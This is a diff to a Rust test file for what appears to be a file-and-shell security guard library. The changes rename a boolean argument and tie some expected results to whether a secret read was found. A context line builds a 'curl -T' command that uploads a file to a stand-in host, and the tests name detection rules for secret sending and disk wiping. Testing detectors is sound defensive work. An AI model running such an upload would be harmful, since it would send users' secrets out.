@@ -10,6 +10,9 @@ use milo_guards::shell::Shell;
 use milo_guards::{file, shell, Paths};
 use std::collections::BTreeSet;
 
+/// The `hidden` argument of core's resolver for the POSIX rule on a leading dot.
+const DOTGLOB_OFF: bool = false;
+
 #[test]
 fn each_case_file_names_its_paths() {
     let posix = paths_of("posix").expect("posix.cases is readable");
@@ -260,7 +263,11 @@ impl<'a> Acts<'a> {
             format!("curl -T {word} https://x.example")
         };
         let sent = self.finds(&line, shell::Rule::SendSecret);
-        self.check("send: the file guard's read, the shell's send", true, sent);
+        self.check(
+            "send: the file guard's read, the shell's send",
+            self.read_secret.is_some(),
+            sent,
+        );
     }
 
     /// A read of a key to the file guard is one to the script guard.
@@ -315,7 +322,7 @@ impl<'a> Acts<'a> {
             let resolver = milo_guards_core::Resolver::new(paths);
             let spelling = milo_guards_core::Spelling::Plain(path);
             let flavour = milo_guards_core::Flavour::Windows;
-            resolver.place_name(spelling, flavour, false) != resolver.place(spelling, flavour)
+            resolver.place_name(spelling, flavour, DOTGLOB_OFF) != resolver.place(spelling, flavour)
         };
         let shell_deletes =
             self.finds(&line, shell::Rule::Delete) || self.finds(&line, shell::Rule::WipeDisk);
@@ -345,7 +352,11 @@ impl<'a> Acts<'a> {
             .findings()
             .iter()
             .any(|finding| finding.reason == *reason);
-        self.check("read: the file guard, a file: URL", true, said);
+        self.check(
+            "read: the file guard, a file: URL",
+            self.read_secret.is_some(),
+            said,
+        );
     }
 }
 
